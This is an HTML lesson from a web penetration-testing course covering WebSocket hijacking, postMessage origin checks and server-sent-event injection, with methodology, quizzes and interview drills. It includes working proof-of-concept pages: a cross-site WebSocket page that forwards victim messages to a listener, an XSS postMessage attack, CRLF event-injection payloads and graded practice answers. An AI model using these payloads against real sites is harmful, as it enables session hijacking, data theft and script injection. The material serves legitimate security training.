@@ -1,0 +1,334 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>11.6 · WSTG-CLNT-09/10/20 · WebSockets, web messaging &amp; server-sent events</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 11 · Client-side</a>
+  <span>›</span><span>Lesson 11.6</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 11 · Client-side · Lesson 11.6 · WSTG-CLNT-09 + 10 + 20</p>
+<h1>WebSockets, web messaging &amp; server-sent events</h1>
+<p class="subtitle">Three async channels, one recurring failure: trusting the other end.</p>
+<div class="meta">
+  <span><b>Time</b> ~45 min</span>
+  <span><b>You'll be able to</b> test a WebSocket handshake for CSWSH, audit a <code>postMessage</code> origin check, and probe an SSE stream for cross-origin reads and CRLF event injection</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/15-Client-side/09-WebSockets/">WSTG 15.9</a> + <a href="https://wstg.owasp.org/latest/15-Client-side/10-Web_Messaging/">15.10</a> + <a href="https://wstg.owasp.org/latest/15-Client-side/20-Server-Sent_Events/">15.20</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> real-time features — chat, live dashboards, notifications, streamed AI output — are everywhere now, and each uses one of these channels. Cross-site WebSocket hijacking, a sloppy <code>postMessage</code> handler, and a CORS-open SSE stream are all data-exfiltration or XSS findings that scanners rarely catch.
+  <strong>Interviews:</strong> "What's CSWSH and how do you confirm it?" and "what two things must a <code>postMessage</code> receiver always check?" are exactly the questions that show you understand browser trust, not just HTTP.
+  <strong>OSCP / engagements:</strong> each channel is a fresh input surface — the same injection and authorization tests you already know, applied to frames, messages and events the HTTP tooling ignores.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (11.4 &amp; 11.1)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>CORS protects cross-origin <code>fetch</code> reads. A WebSocket handshake isn't subject to CORS the same way — so what single header must the <em>server</em> validate to stop a foreign page opening an authenticated socket?</li>
+    <li>A <code>postMessage</code> receiver gets <code>event.origin</code> and <code>event.data</code>. Which one decides <em>whether</em> to trust the message, and which one must still be treated as untrusted?</li>
+    <li>From 11.1: if a message or event value is written with <code>innerHTML</code> and you control it, what do you have?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. The <code>Origin</code> header in the upgrade handshake — if the server doesn't validate it, any origin can open the socket (Cross-Site WebSocket Hijacking). 2. <code>event.origin</code> decides trust (compare it to the full expected origin); <code>event.data</code> is still attacker-influenced data and must be validated/encoded even from a trusted origin. 3. DOM-based XSS — a message/event source reaching an <code>innerHTML</code> sink is the same source→sink bug.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: every channel needs origin + authz + output discipline</h2>
+<p>Three transports, one checklist. <strong>WebSockets (15.9)</strong> open a full-duplex channel after an HTTP upgrade handshake; <a href="https://wstg.owasp.org/latest/15-Client-side/09-WebSockets/">it is the server's responsibility to verify the <code>Origin</code> header in that handshake, and if it doesn't, the socket accepts connections from any origin</a> — the <a href="https://wstg.owasp.org/latest/15-Client-side/09-WebSockets/">Cross-Site WebSocket Hijacking (CSWSH)</a> bug. <strong>Web messaging (15.10)</strong> lets windows on different origins talk via <code>postMessage</code>; the receiver must <a href="https://wstg.owasp.org/latest/15-Client-side/10-Web_Messaging/">verify <code>event.origin</code> before acting, and still treat <code>event.data</code> as untrusted</a> — and the sender must not use <code>*</code> as <code>targetOrigin</code>. <strong>Server-Sent Events (15.20)</strong> push a one-way <code>text/event-stream</code> over ordinary HTTP read with <code>EventSource</code> or <code>fetch</code>; its weaknesses are <a href="https://wstg.owasp.org/latest/15-Client-side/20-Server-Sent_Events/">cross-origin reads, missing per-event authorization, event-stream injection via line breaks, and event data inserted unsafely into the page</a>. The recurring question across all three: <em>does the app actually verify who's on the other end, and does it treat what arrives as untrusted?</em></p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it top to bottom on every target.</p>
+<div class="method">
+  <div class="mhead">Test WebSockets, web messaging &amp; SSE — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Identify each async channel, then verify it validates the other party's origin, enforces authentication and authorization on every frame/message/event, and treats incoming data as untrusted.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>WebSockets: <code>ws://</code>/<code>wss://</code> URLs in the JS, the <em>WS</em> tab in DevTools, the upgrade handshake. Web messaging: <code>postMessage(</code> calls and <code>addEventListener("message", …)</code> handlers. SSE: <code>new EventSource(</code>, a <code>text/event-stream</code> response, endpoints like <code>/stream</code>, <code>/events</code>, <code>/sse</code>, <code>/notifications</code>, and <code>fetch</code> wrappers that stream LLM output.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>WS: capture the handshake and note how it authenticates (cookie? first-message token?). Messaging: read each <code>message</code> handler and check whether it compares <code>event.origin</code> to the full expected origin before acting. SSE: open the stream with <code>curl -N</code> and see what it pushes, and how it's authenticated.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>WS (CSWSH): from a page on an origin you control, while logged in to the target in the <em>browser</em>, run <code>new WebSocket("wss://target/…")</code> — if it connects with the victim's cookies and you can read data or send authenticated frames, it's vulnerable. Then test per-message authorization: replay account A's subscribe/join frame on B's socket with A's IDs. Messaging: send messages from a foreign window and look for origin checks beaten by <code>indexOf</code>/<code>startsWith</code>/unanchored regex, a bare-hostname compare that never matches (so the else-branch runs), or no check at all, plus a <code>data</code> value reaching <code>eval</code>/<code>innerHTML</code>. SSE: test cross-origin reads with <code>withCredentials</code> (reflected/loose/<code>null</code> origins), per-event authorization with two accounts, <code>Last-Event-ID</code> replay, and CRLF event-stream injection (<code>%0d</code>/<code>%0a</code>) through any value reflected in the stream.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>CSWSH must be proven from a <em>browser</em> on a foreign origin, not a standalone client (which can set any <code>Origin</code>, so it proves nothing). Messaging: your foreign-origin message actually triggers the sensitive action or XSS. SSE: your origin reads the victim's events, or your injected <code>event:</code>/<code>data:</code> lines appear in other users' streams. Capture the handshake/message/stream and the effect.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>A WebSocket that authenticates with a token in the first message or a non-cookie header, where a foreign page can't reuse the victim's session just by opening a socket (Origin isn't the main control); a "successful" cross-origin connect from wscat/websocat (meaningless — it can forge <code>Origin</code>); a <code>postMessage</code> receiver that validates origin <em>and</em> uses <code>textContent</code>; and JSON-on-one-<code>data:</code>-line SSE, which is safe from CRLF injection because JSON encodes line breaks.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>WS: the handshake validates <code>Origin</code> by exact scheme/host/port, authenticates and authorizes every frame, and revokes on logout/role change. Messaging: every receiver checks <code>event.origin</code> against the full origin and treats <code>event.data</code> safely; senders never use <code>*</code>. SSE: streams authorize per channel and per event, use an exact CORS allow-list for credentialed reads, strip CR/LF from reflected values, and send event data to safe sinks. Then record it as sound.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>CSWSH lets a foreign site drive the victim's authenticated socket — read their messages, perform actions. A weak <code>postMessage</code> handler is cross-origin data theft or DOM XSS. An open or under-authorized SSE stream leaks other users' private events, and event-stream injection can forge events (e.g. a spoofed <code>admin</code> event) to every subscriber.</div></div>
+</div>
+
+<h2><span class="num">03</span>The three channels, side by side</h2>
+<table>
+  <thead><tr><th>Channel</th><th>Signature flaw</th><th>How you confirm it</th></tr></thead>
+  <tbody>
+    <tr><td><b>15.9 WebSockets</b></td><td>handshake doesn't validate <code>Origin</code> → CSWSH; or missing per-frame authz</td><td>open <code>new WebSocket()</code> from a foreign origin <em>in a browser</em>, logged in; replay A's frame on B's socket</td></tr>
+    <tr><td><b>15.10 Web messaging</b></td><td>receiver skips/partial-matches <code>event.origin</code>; <code>data</code> → <code>innerHTML</code>/<code>eval</code></td><td>send a message from a foreign window; watch it trigger an action or XSS</td></tr>
+    <tr><td><b>15.20 Server-Sent Events</b></td><td>cross-origin read; missing per-event authz; CRLF event injection</td><td><code>EventSource(…, {withCredentials:true})</code> from your origin; inject <code>%0d%0a event:</code> through a reflected value</td></tr>
+  </tbody>
+</table>
+<p class="muted">The partial-match trap you saw in CORS and trusted-domain email returns here. WSTG's messaging example tries to allow every subdomain with <code>e.origin.indexOf(".owasp.org") != -1</code> — but <code>www.owasp.org.attacker.com</code> matches it. And a check like <code>event.origin === "example.com"</code> <em>never</em> matches, because the real origin is a full serialized origin such as <code>https://example.com</code> — so a careless developer may fall through to processing the message anyway. Compare the full, parsed origin, exactly.</p>
+
+<h3>Event-stream injection, concretely</h3>
+<pre><code><span class="c"># a chat message written as "data: &lt;message&gt;" with CR/LF not stripped…</span>
+hi\r\revent: admin\rdata: {"action":"logout"}
+<span class="c"># …arrives in every subscriber's stream as TWO events: the message, and a forged admin event</span>
+data: hi
+
+event: admin
+data: {"action":"logout"}</code></pre>
+<p class="explain">A lone carriage return (<code>\r</code>) is enough, and sanitizers that strip only <code>\n</code> miss it. JSON-encoding the value on one <code>data:</code> line is safe, because JSON escapes line breaks inside strings — that's the fix and the false-positive check in one.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="WebSocket handshake origin check, postMessage receiver origin check, and SSE cross-origin read and event injection">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">Three channels, same trust question</text>
+
+  <g>
+    <rect x="22" y="42" width="192" height="222" rx="7" fill="none" stroke="var(--rule)"/>
+    <text x="118" y="62" text-anchor="middle" font-weight="700">WebSocket</text>
+    <text x="118" y="82" text-anchor="middle" font-size="10" fill="var(--muted)">attacker page (logged-in victim)</text>
+    <rect x="38" y="92" width="160" height="40" rx="5" fill="var(--accent)" opacity="0.10" stroke="var(--accent)" opacity="0.6"/>
+    <text x="118" y="110" text-anchor="middle" font-size="9.5">new WebSocket(wss://target)</text>
+    <text x="118" y="124" text-anchor="middle" font-size="9" fill="var(--muted)">browser adds cookie + Origin</text>
+    <text x="118" y="150" text-anchor="middle" font-size="10">server checks Origin?</text>
+    <text x="118" y="172" text-anchor="middle" font-size="9.5" fill="var(--bad)">no → CSWSH</text>
+    <text x="118" y="188" text-anchor="middle" font-size="9" fill="var(--muted)">foreign page drives the socket</text>
+    <text x="118" y="214" text-anchor="middle" font-size="9.5" fill="var(--muted)">+ replay A's frame</text>
+    <text x="118" y="228" text-anchor="middle" font-size="9" fill="var(--muted)">on B's socket (per-msg authz)</text>
+    <text x="118" y="252" text-anchor="middle" font-size="9" fill="var(--muted)">prove in a BROWSER, not wscat</text>
+  </g>
+
+  <g>
+    <rect x="224" y="42" width="192" height="222" rx="7" fill="none" stroke="var(--rule)"/>
+    <text x="320" y="62" text-anchor="middle" font-weight="700">postMessage</text>
+    <text x="320" y="82" text-anchor="middle" font-size="10" fill="var(--muted)">attacker window → target window</text>
+    <rect x="240" y="92" width="160" height="40" rx="5" fill="var(--accent)" opacity="0.10" stroke="var(--accent)" opacity="0.6"/>
+    <text x="320" y="110" text-anchor="middle" font-size="9">w.postMessage(payload,"*")</text>
+    <text x="320" y="124" text-anchor="middle" font-size="9" fill="var(--muted)">from a foreign origin</text>
+    <text x="320" y="152" text-anchor="middle" font-size="10">receiver checks event.origin?</text>
+    <text x="320" y="174" text-anchor="middle" font-size="9.5" fill="var(--bad)">no / partial → trusted</text>
+    <text x="320" y="196" text-anchor="middle" font-size="10">data → innerHTML / eval?</text>
+    <text x="320" y="216" text-anchor="middle" font-size="9.5" fill="var(--bad)">yes → DOM XSS</text>
+    <text x="320" y="244" text-anchor="middle" font-size="9" fill="var(--muted)">origin decides trust;</text>
+    <text x="320" y="257" text-anchor="middle" font-size="9" fill="var(--muted)">data stays untrusted</text>
+  </g>
+
+  <g>
+    <rect x="426" y="42" width="192" height="222" rx="7" fill="none" stroke="var(--rule)"/>
+    <text x="522" y="62" text-anchor="middle" font-weight="700">Server-Sent Events</text>
+    <text x="522" y="82" text-anchor="middle" font-size="10" fill="var(--muted)">EventSource over plain HTTP GET</text>
+    <rect x="442" y="92" width="160" height="40" rx="5" fill="var(--accent)" opacity="0.10" stroke="var(--accent)" opacity="0.6"/>
+    <text x="522" y="110" text-anchor="middle" font-size="8.5">EventSource(url,{withCredentials})</text>
+    <text x="522" y="124" text-anchor="middle" font-size="9" fill="var(--muted)">from attacker origin</text>
+    <text x="522" y="150" text-anchor="middle" font-size="10">CORS allows your origin?</text>
+    <text x="522" y="170" text-anchor="middle" font-size="9.5" fill="var(--bad)">yes → read victim events</text>
+    <text x="522" y="194" text-anchor="middle" font-size="10">CR/LF in reflected value?</text>
+    <text x="522" y="214" text-anchor="middle" font-size="9.5" fill="var(--bad)">yes → inject events</text>
+    <text x="522" y="240" text-anchor="middle" font-size="9" fill="var(--muted)">also: per-event authz,</text>
+    <text x="522" y="253" text-anchor="middle" font-size="9" fill="var(--muted)">Last-Event-ID replay</text>
+  </g>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — probe all three channels</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Run everything in <code>wsl</code>: install the WebSocket CLI (<code>npm i -g wscat</code>), use <code>curl</code> for SSE, and serve small PoC pages with <code>python3 -m http.server</code>. Keep Juice Shop (localhost:3000) running to watch real WebSocket traffic in the browser's <em>Network → WS</em> tab. CSWSH is only ever proven from a browser, so the browser is your main tool here.</p></div>
+
+<ol class="steps">
+  <li><b>Spot the WebSocket and read its handshake</b>
+<pre><code><span class="c"># connect a CLI client (this proves the endpoint exists, NOT that CSWSH works)</span>
+wscat -c ws://localhost:3000/socket.io/?EIO=4&amp;transport=websocket</code></pre>
+<p class="explain">In DevTools (Network → WS) you see the <code>Upgrade</code> handshake and the frames. A CLI client is for reading/replaying the protocol — it can set any <code>Origin</code>, so a successful connection from it means nothing for CSWSH; you must test from a browser.</p></li>
+
+  <li><b>Prove (or disprove) CSWSH from a foreign origin</b>
+<pre><code><span class="c"># served from http://localhost:8080 — a DIFFERENT origin than :3000</span>
+printf '%s' '&lt;script&gt;var w=new WebSocket("ws://localhost:3000/socket.io/?EIO=4&amp;transport=websocket");w.onmessage=e=&gt;fetch("http://localhost:9001/x?"+encodeURIComponent(e.data))&lt;/script&gt;' &gt; ~/clnt/cswsh.html</code></pre>
+<p class="explain">Load this while "logged in" to the target. The browser attaches the victim's cookies and the page's real <code>Origin</code> automatically. If the socket connects and your listener receives the victim's messages, the server failed to validate <code>Origin</code> — confirmed CSWSH. If it rejects the handshake, the origin check holds.</p></li>
+
+  <li><b>Audit a <code>postMessage</code> receiver and attack it</b>
+<pre><code><span class="c"># a deliberately-vulnerable receiver: no origin check, data → innerHTML</span>
+printf '%s' '&lt;div id=o&gt;&lt;/div&gt;&lt;script&gt;onmessage=e=&gt;{document.getElementById("o").innerHTML=e.data}&lt;/script&gt;' &gt; ~/clnt/recv.html
+<span class="c"># an attacker page that frames it and sends a payload cross-origin</span>
+printf '%s' '&lt;iframe id=f src="http://localhost:8080/recv.html"&gt;&lt;/iframe&gt;&lt;script&gt;f.onload=()=&gt;f.contentWindow.postMessage("&lt;img src=x onerror=alert(document.domain)&gt;","*")&lt;/script&gt;' &gt; ~/clnt/send.html</code></pre>
+<p class="explain">The receiver trusts any origin and drops <code>e.data</code> into <code>innerHTML</code> — two failures at once. Loading <code>send.html</code> fires the message and the <code>onerror</code> runs: cross-origin DOM XSS. A secure receiver would check <code>event.origin</code> against the full expected origin and use <code>textContent</code>.</p></li>
+
+  <li><b>Read an SSE stream and test cross-origin + injection</b>
+<pre><code><span class="c"># read a stream as it arrives (-N disables buffering)</span>
+curl.exe -N -H "Accept: text/event-stream" -H "Cookie: session=SID" https://target.example/api/stream
+<span class="c"># event-stream injection: send a value with CR/LF through a reflected field</span>
+hi%0d%0aevent:%20admin%0d%0adata:%20{"action":"logout"}</code></pre>
+<p class="explain"><code>-N</code> shows events live. If a value you send is reflected into a <code>data:</code> line without stripping CR/LF, your injected <code>event: admin</code> appears as a separate, forged event in every subscriber's stream. For cross-origin reads you'd open <code>new EventSource(url,{withCredentials:true})</code> from your origin and see whether the victim's events arrive.</p></li>
+
+  <li><b>Test per-message / per-event authorization</b>
+<pre><code><span class="c"># with two tester accounts: capture A's subscribe frame, replay it on B's socket</span>
+{"type":"subscribe","channel":"conversation","id":"c_a"}</code></pre>
+<p class="explain">Send A's frame (with A's channel id) on account B's authenticated socket. If B receives <code>c_a</code>'s history or later events, authorization is missing on the channel — the "authorized the first snapshot but keeps broadcasting" failure. The same replay logic applies to SSE channel IDs and <code>Last-Event-ID</code>.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">You identified each channel, tested CSWSH from a real browser, attacked a <code>postMessage</code> receiver, and probed the SSE stream for cross-origin reads, CRLF injection and per-event authz. Document each with the handshake/message/stream and the effect. If the handshake validated <code>Origin</code> exactly, every receiver checked <code>event.origin</code> and used safe sinks, and streams authorized per event with CR/LF stripped, you'd record "channels validate origin and authorize per message — not vulnerable."</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the command / payload</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model='wscat -c wss://target.example/ws -o https://attacker.example -H "Cookie: session=SESSION_ID"'>
+    <p class="task-text"><b>1.</b> Write a <code>wscat</code> command that replays a handshake with a chosen <code>Origin</code> and the victim's session cookie.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"wscat|websocat", "ok":"Uses a WebSocket CLI", "miss":"Use wscat/websocat"},
+        {"re":"-c|wss?://", "ok":"Connects to the socket", "miss":"Give the ws://wss:// URL with -c"},
+        {"re":"-o|Origin", "ok":"Sets an Origin", "miss":"Set the Origin with -o"},
+        {"re":"Cookie|session", "ok":"Sends the session cookie", "miss":"Pass the victim's session cookie with -H"} ]
+    </script>
+    <p class="model-note">Useful for protocol replay — but remember, a CLI can forge <code>Origin</code>, so CSWSH itself must be confirmed from a browser.</p>
+  </div>
+  <div class="task" data-model='targetWindow.postMessage("&lt;img src=x onerror=alert(document.domain)&gt;","*")'>
+    <p class="task-text"><b>2.</b> Write the <code>postMessage</code> call an attacker page sends to a receiver that has no origin check and writes <code>data</code> to <code>innerHTML</code>.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"postMessage", "ok":"Sends a web message", "miss":"Use postMessage()"},
+        {"re":"<img|onerror|<script", "ok":"Carries an HTML/JS payload", "miss":"Send a payload that executes via the innerHTML sink"},
+        {"re":"alert|document\\.domain", "ok":"Proves execution", "miss":"Call alert(document.domain)"} ]
+    </script>
+    <p class="model-note">Works only because the receiver skips the origin check and uses <code>innerHTML</code> instead of <code>textContent</code>.</p>
+  </div>
+  <div class="task" data-model='hi%0d%0aevent:%20admin%0d%0adata:%20{"action":"logout"}'>
+    <p class="task-text"><b>3.</b> Write an event-stream injection payload (through a reflected SSE value) that forges a second <code>admin</code> event.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"%0d|%0a|\\\\r|\\\\n", "ok":"Injects CR/LF line breaks", "miss":"Include CR/LF (%0d/%0a) to split the stream"},
+        {"re":"event:", "ok":"Adds a forged event field", "miss":"Inject an event: line"},
+        {"re":"admin|data:", "ok":"Builds the forged event", "miss":"Add the forged event's data/type"} ]
+    </script>
+    <p class="model-note">A lone <code>%0d</code> is enough; JSON-encoding the value on one <code>data:</code> line is the fix (and the false-positive check).</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="3">
+    <p class="q-text">1. What is Cross-Site WebSocket Hijacking (CSWSH)?</p>
+    <ol class="q-options">
+      <li>Guessing the WebSocket URL by brute force</li>
+      <li>Downgrading <code>wss://</code> to <code>ws://</code> in transit</li>
+      <li>A foreign origin opens an authenticated socket because the server didn't validate the handshake <code>Origin</code></li>
+      <li>Flooding the socket with frames to exhaust memory</li>
+    </ol>
+    <div class="q-explain">If the server skips origin validation on the upgrade handshake, a page on any origin can open a socket that rides the victim's cookies — CSWSH.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">2. Why can't you confirm CSWSH with wscat or websocat alone?</p>
+    <ol class="q-options">
+      <li>A standalone client can set any <code>Origin</code> header, so a successful connect proves nothing about the server's check</li>
+      <li>Those tools cannot send cookies at all</li>
+      <li>They only support <code>ws://</code>, never <code>wss://</code></li>
+      <li>They always get blocked by the same-origin policy</li>
+    </ol>
+    <div class="q-explain">The browser forbids script from forging <code>Origin</code>; a CLI can forge it freely, so only a real browser on a foreign origin demonstrates the hijack.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">3. A <code>postMessage</code> receiver does <code>if (event.origin === "chat.example.com") {…}</code>. What's wrong?</p>
+    <ol class="q-options">
+      <li>Nothing — that's the correct, exact comparison</li>
+      <li><code>event.origin</code> is always <code>null</code> for cross-origin messages</li>
+      <li><code>postMessage</code> can't be used across origins at all</li>
+      <li>The real origin is a full serialized origin like <code>https://chat.example.com</code>, so a bare-hostname compare never matches</li>
+    </ol>
+    <div class="q-explain"><code>event.origin</code> includes the scheme (and non-default port); comparing to a bare hostname never matches, and a careless else-branch may process the message anyway.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">4. A receiver verifies <code>event.origin</code> correctly but then does <code>el.innerHTML = event.data</code>. Safe?</p>
+    <ol class="q-options">
+      <li>Yes — a verified origin makes the data trustworthy</li>
+      <li>No — <code>event.data</code> is still untrusted; writing it to <code>innerHTML</code> is a DOM XSS sink</li>
+      <li>Yes — <code>innerHTML</code> automatically sanitizes messages</li>
+      <li>No — but only if the message is longer than 1 KB</li>
+    </ol>
+    <div class="q-explain">Origin decides whether to trust the <em>sender</em>; the data itself is externally sourced and must go to a safe sink like <code>textContent</code> or be sanitized.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">5. How does event-stream (SSE) injection forge an extra event?</p>
+    <ol class="q-options">
+      <li>A reflected value containing CR/LF adds new <code>event:</code>/<code>data:</code> lines, which the browser parses as a separate event</li>
+      <li>It overflows the <code>EventSource</code> reconnect buffer</li>
+      <li>It changes the response's content type to HTML</li>
+      <li>It requires the attacker to control the server's TLS key</li>
+    </ol>
+    <div class="q-explain">The stream format is line-based; unstripped CR/LF in a <code>data:</code> value lets the attacker add fields or whole events — a lone <code>\r</code> suffices.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">6. <span class="muted">(from 11.4)</span> How does a credentialed cross-origin SSE read get allowed?</p>
+    <ol class="q-options">
+      <li>SSE ignores CORS because it is one-way</li>
+      <li>Only if the stream uses <code>ws://</code> instead of HTTP</li>
+      <li>With <code>withCredentials:true</code> plus a response <code>ACAO</code> matching the page's exact origin and <code>ACAC: true</code></li>
+      <li>Whenever the stream is served over HTTPS</li>
+    </ol>
+    <div class="q-explain">SSE is plain HTTP under CORS; a credentialed read needs the same reflected/exact-origin + <code>Allow-Credentials</code> conditions as any CORS read — the 11.4 misconfigurations apply.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">7. <span class="muted">(from 11.1)</span> Across all three channels, what single defensive habit stops the data from becoming code in the page?</p>
+    <ol class="q-options">
+      <li>Always using <code>ws://</code> instead of <code>wss://</code></li>
+      <li>Treating incoming frames/messages/events as untrusted and inserting them with safe sinks (<code>textContent</code>) or after sanitization</li>
+      <li>Setting a long <code>Access-Control-Max-Age</code></li>
+      <li>Disabling automatic reconnection</li>
+    </ol>
+    <div class="q-explain">No matter the transport, data from the other end is a source; sending it to <code>innerHTML</code>/<code>eval</code> is DOM XSS, while <code>textContent</code> or a sanitizer keeps it inert — the 11.1 lesson.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What are the main security concerns with WebSockets, web messaging and SSE?</p>
+  <p class="ivsay">"All three are channels where the browser trusts the other end, and each fails the same way. WebSockets: the server must validate the handshake <code>Origin</code>, or any site can open an authenticated socket — that's CSWSH — and it must authorize every frame, not just the connect. Web messaging: the receiver must check <code>event.origin</code> against the full origin before acting, and still treat <code>event.data</code> as untrusted. SSE: it's HTTP under CORS, so streams can be read cross-origin, under-authorized per event, or injected with CRLF. The common thread is verify who's talking and distrust what they send."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test a WebSocket for cross-site hijacking and broken authorization?</p>
+  <p class="ivsay">"I find the <code>ws://</code>/<code>wss://</code> endpoint and read the handshake to see how it authenticates — cookie or first-message token. For CSWSH I test from a real browser: logged in to the target, I load a page on an origin I control that runs <code>new WebSocket()</code> to the endpoint; if it connects with the victim's cookies and I can read data, the origin check is missing. Then per-message authz: with two accounts I capture A's subscribe frame and replay it on B's socket with A's IDs, checking both the immediate response and later pushed events, and I confirm the socket stops serving private events after logout or a role change."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">Your cross-origin WebSocket connected successfully. Is that automatically CSWSH?</p>
+  <p class="ivsay">"Only if the connection was from a browser and the socket authenticates with something the browser sends automatically — a cookie. If I connected from wscat, that proves nothing, because a CLI can forge <code>Origin</code>. And if the socket's real credential is a token in the first message or a non-cookie header, a foreign page can't reuse the victim's session just by opening the socket, so <code>Origin</code> isn't the control that matters — it's not CSWSH. I confirm it by reading the victim's data or sending an authenticated frame from the foreign browser page."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How are these three channels secured?</p>
+  <p class="ivsay">"WebSockets: validate the handshake <code>Origin</code> by exact scheme/host/port, authenticate and authorize every frame, and revoke on logout or role change; use <code>wss://</code>. Web messaging: the receiver checks <code>event.origin</code> against the full expected origin and treats <code>event.data</code> as untrusted — safe sinks, not <code>innerHTML</code>/<code>eval</code> — and the sender names an explicit <code>targetOrigin</code>, never <code>*</code>. SSE: authorize per channel and per event, use an exact CORS allow-list for credentialed streams, strip CR/LF from reflected values (or JSON-encode on one <code>data:</code> line), and treat <code>Last-Event-ID</code> as untrusted input. Each fix restores the 'verify the peer, distrust the payload' discipline."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">A chat app streams messages over SSE and renders them as Markdown. What do you test?</p>
+  <p class="ivsay">"Several things. First the client handler: streamed Markdown rendered to HTML is a classic DOM XSS sink, so I send a message with raw HTML or a dangerous link and see if it executes — the same AI-output surface from 11.1. Then the stream itself: is it readable cross-origin with <code>withCredentials</code>, does account B receive account A's channel events, and can I inject a CRLF into a message so a forged <code>event: admin</code> reaches every subscriber? I also test <code>Last-Event-ID</code> replay for events from before I had access. I report whichever lands — XSS, cross-tenant leak, or event forgery — with the stream capture as evidence."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#clientside">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Run the CSWSH browser PoC and the <code>postMessage</code> attack, and paste what your listener/alert shows. We'll decide whether your target's socket really relies on <code>Origin</code> or on a message token, and write up the strongest of the three findings in the TCS template.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/15-Client-side/09-WebSockets/">WSTG 15.9 — WebSockets</a>, <a href="https://wstg.owasp.org/latest/15-Client-side/10-Web_Messaging/">15.10 — Web Messaging</a> and <a href="https://wstg.owasp.org/latest/15-Client-side/20-Server-Sent_Events/">15.20 — Server-Sent Events</a>. ~15 minutes. The WebSockets "Per-Message Authorization" block and the SSE "Event Stream Injection" section are the parts that turn a protocol note into a finding.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/websockets/lab-manipulating-messages-to-exploit-vulnerabilities">Manipulating WebSocket messages to exploit vulnerabilities</a> <span class="lvl lvl-A">Apprentice</span> &nbsp;·&nbsp; <a href="https://portswigger.net/web-security/dom-based/controlling-the-web-message-source/lab-dom-xss-using-web-messages">DOM XSS using web messages</a> <span class="lvl lvl-P">Practitioner</span></p>
+  <p class="practice thm" style="margin:.25rem 0;"><span class="plabel">TryHackMe</span> <a href="https://tryhackme.com/room/wsrequestsmuggling">Request Smuggling: WebSockets</a> <span class="tier tier-P">Premium</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">TryHackMe rooms marked Free / Premium; a PortSwigger lab needs a free Academy account.</p>
+</div>
+
+<div class="next">
+  <a href="0005-clickjacking-reverse-tabnabbing.html">← 11.5 · Clickjacking &amp; reverse tabnabbing</a>
+  <a href="0007-browser-storage-script-inclusion.html">Next: 11.7 · Browser storage &amp; script inclusion →</a>
